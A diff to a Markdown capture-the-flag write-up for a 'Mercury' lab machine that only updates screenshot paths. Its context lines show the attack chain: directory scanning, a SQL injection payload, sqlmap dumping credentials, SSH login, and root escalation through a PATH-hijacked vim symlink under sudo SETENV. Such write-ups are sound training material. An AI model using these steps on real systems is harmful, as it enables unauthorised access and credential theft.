@@ -32,7 +32,7 @@ to full system compromise.
 sudo arp-scan 192.168.1.0-192.168.1.250
 ```
 
-![ARP scan result](ScreenShots/Arp-scan.png)
+![ARP scan result](mercury/ScreenShots/Arp-scan.png)
 
 Identified the target at `192.168.1.120`.
 
@@ -55,7 +55,7 @@ Result: two open services.
 http://192.168.1.120:8080
 ```
 
-![Site under development](ScreenShots/http:ip-8080.png)
+![Site under development](mercury/ScreenShots/http%3Aip-8080.png)
 
 The root page returned a generic "site under development" message — not a
 dead end, just a sign to look for other paths on the server rather than
@@ -67,7 +67,7 @@ assuming nothing was there.
 dirb http://192.168.1.120:8080/
 ```
 
-![Dirb scan finding robots.txt](ScreenShots/dirb-command.png)
+![Dirb scan finding robots.txt](mercury/ScreenShots/dirb-command.png)
 
 Found `/robots.txt`.
 
@@ -77,7 +77,7 @@ Found `/robots.txt`.
 http://192.168.1.120:8080/robots.txt
 ```
 
-![robots.txt contents](ScreenShots/http:ip-8080-robots.png)
+![robots.txt contents](mercury/ScreenShots/http%3Aip-8080-robots.png)
 
 `robots.txt` disallowed `/`, which — rather than hiding the site — pointed
 back at it. Browsing to `/*` forced a Django error page that leaked the
@@ -87,7 +87,7 @@ real URL patterns the app handles:
 http://192.168.1.120:8080/*
 ```
 
-![Error page leaking the mercuryfacts path](ScreenShots/http:ip:8080-*.png)
+![Error page leaking the mercuryfacts path](mercury/ScreenShots/http%3Aip%3A8080-*.png)
 
 That revealed `/mercuryfacts/`, which has a working page with a "Load a
 fact" button that passes a `fact id` parameter — a classic injectable
@@ -97,7 +97,7 @@ pattern worth testing.
 http://192.168.1.120:8080/mercuryfacts/
 ```
 
-![mercuryfacts page](ScreenShots/http:ip-8080-mercuryfacts.png)
+![mercuryfacts page](mercury/ScreenShots/http%3Aip-8080-mercuryfacts.png)
 
 ---
 
@@ -112,7 +112,7 @@ with a classic payload:
 'or'1'='1'--
 ```
 
-![Manual SQLi test on the parameter](ScreenShots/http:-ip-8080-'or'1'='1'--.png)
+![Manual SQLi test on the parameter](mercury/ScreenShots/http%3A-ip-8080-%27or%271%27%3D%271%27--.png)
 
 This confirmed the parameter was reacting to injected SQL syntax rather
 than just being a dead end — enough signal to bring in sqlmap for a full
@@ -124,8 +124,8 @@ automated test.
 sqlmap -u http://192.168.1.120:8080/mercuryfacts/ --dbs --batch
 ```
 
-![sqlmap --dbs result, part 1](ScreenShots/sql-dbs-batch.png)
-![sqlmap --dbs result, part 2](ScreenShots/sql-dbs-batch-part2.png)
+![sqlmap --dbs result, part 1](mercury/ScreenShots/sql-dbs-batch.png)
+![sqlmap --dbs result, part 2](mercury/ScreenShots/sql-dbs-batch-part2.png)
 
 Confirmed the `fact id` parameter was injectable (MySQL, time-based blind)
 and enumerated available databases — `mercury` stood out.
@@ -134,8 +134,8 @@ and enumerated available databases — `mercury` stood out.
 sqlmap -u http://192.168.1.120:8080/mercuryfacts -D mercury --dumpall --batch
 ```
 
-![sqlmap --dumpall result, part 1](ScreenShots/sql-dumpall-batch.png)
-![sqlmap --dumpall result, part 2](ScreenShots/sql-dumpall-batch-part2.png)
+![sqlmap --dumpall result, part 1](mercury/ScreenShots/sql-dumpall-batch.png)
+![sqlmap --dumpall result, part 2](mercury/ScreenShots/sql-dumpall-batch-part2.png)
 
 Dumped the database's contents, which included a `users` table with a
 `webmaster` account and password.
@@ -153,13 +153,13 @@ scan runs unattended — standard for a non-interactive dump like this.
 ssh webmaster@192.168.1.120
 ```
 
-![SSH login as webmaster](ScreenShots/ssh-webmaster.png)
+![SSH login as webmaster](mercury/ScreenShots/ssh-webmaster.png)
 
 ```bash
 cat user_flag.txt
 ```
 
-![Reading user_flag.txt](ScreenShots/cat-user_flag-txt-webmaster.png)
+![Reading user_flag.txt](mercury/ScreenShots/cat-user_flag-txt-webmaster.png)
 
 ```bash
 cd mercury_proj/
@@ -173,7 +173,7 @@ cat notes.txt
 echo "bWVyY3VyeW1lYW5kaWFtZXRlcmlzNDg4MGttCg==" | base64 -d
 ```
 
-![Decoding the base64 password](ScreenShots/webmaster-echo-"bwvy".png)
+![Decoding the base64 password](mercury/ScreenShots/webmaster-echo-%22bwvy%22.png)
 
 Decoded to the password for a `linuxmaster` account.
 
@@ -191,7 +191,7 @@ su linuxmaster
 sudo -l
 ```
 
-![sudo -l showing SETENV on check_syslog.sh](ScreenShots/linuxmaster-sudo-l.png)
+![sudo -l showing SETENV on check_syslog.sh](mercury/ScreenShots/linuxmaster-sudo-l.png)
 
 Result: `linuxmaster` can run `/usr/bin/check_syslog.sh` as root, with the
 `SETENV` tag.
@@ -208,7 +208,7 @@ user running it, even though the script itself runs as root.
 cat /usr/bin/check_syslog.sh
 ```
 
-![Contents of check_syslog.sh](ScreenShots/linuxmaster-cat-usr-bin-check_syslog.png)
+![Contents of check_syslog.sh](mercury/ScreenShots/linuxmaster-cat-usr-bin-check_syslog.png)
 
 ```bash
 #!/bin/bash
@@ -225,7 +225,7 @@ ln -s /usr/bin/vim tail
 export PATH=$(pwd):$PATH
 ```
 
-![Creating the fake tail symlink](ScreenShots/linuxmaster-ln-s-usr-bin-vim-tail.png)
+![Creating the fake tail symlink](mercury/ScreenShots/linuxmaster-ln-s-usr-bin-vim-tail.png)
 
 ```bash
 sudo --preserve-env=PATH /usr/bin/check_syslog.sh
@@ -243,7 +243,7 @@ cd /root
 cat root_flag.txt
 ```
 
-![Root flag captured](ScreenShots/cat-root-flag.png)
+![Root flag captured](mercury/ScreenShots/cat-root-flag.png)
 
 Inside vim, `:!/bin/bash` runs a shell command without closing the editor.
 Since vim itself is running as root at this point, the shell it spawns is
